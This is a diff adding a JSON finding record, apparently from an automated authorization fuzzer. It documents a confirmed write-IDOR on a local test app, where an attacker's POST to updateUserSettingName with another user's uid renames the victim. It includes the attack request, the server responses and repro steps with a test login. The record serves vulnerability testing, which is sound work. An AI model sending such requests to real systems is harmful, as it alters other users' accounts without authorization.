@@ -1,0 +1,56 @@
+[
+  {
+    "hypothesis_id": "write-idor-1",
+    "vuln_class": "write_idor",
+    "status": "confirmed",
+    "evidence": {
+      "owner_baseline": {
+        "status": 200,
+        "size": 65,
+        "body": {
+          "uid": "39",
+          "iconImg": null,
+          "signName": null,
+          "userName": "fzvictim"
+        }
+      },
+      "attacker_write_request": {
+        "method": "POST",
+        "url": "http://localhost:9088/index.php/Home/Index/updateUserSettingName",
+        "identity": "attacker",
+        "body": {
+          "uid": "39",
+          "type": 1,
+          "value": "fz-victim-idorfuzz"
+        }
+      },
+      "attacker_write_response": {
+        "status": 200,
+        "size": 4,
+        "body": "0200"
+      },
+      "owner_readback_response": {
+        "status": 200,
+        "size": 75,
+        "body": {
+          "uid": "39",
+          "iconImg": null,
+          "signName": null,
+          "userName": "fz-victim-idorfuzz"
+        }
+      }
+    },
+    "repro_steps": [
+      "As victim: GET /index.php/Home/Index/login?phone=13800000002&password=Passw0rd123 -> 'userName' = 'fzvictim'",
+      "As attacker: POST /index.php/Home/Index/updateUserSettingName with body['uid']='39' (not the attacker's own id) and 'value'='fz-victim-idorfuzz'",
+      "As victim: GET /index.php/Home/Index/login?phone=13800000002&password=Passw0rd123 -> 'userName' = 'fz-victim-idorfuzz' = write-IDOR (attacker modified another user's object via a request body field)"
+    ],
+    "oracle": "write_idor",
+    "detail": "attacker (attacker) changed victim's 'userName' 'fzvictim' -> 'fz-victim-idorfuzz' (sent 'fz-victim-idorfuzz', set) at /index.php/Home/Index/updateUserSettingName via body field 'uid'='39'",
+    "locus": {
+      "endpoint": "POST /index.php/Home/Index/updateUserSettingName",
+      "param": "value",
+      "value": "fz-victim-idorfuzz"
+    }
+  }
+]
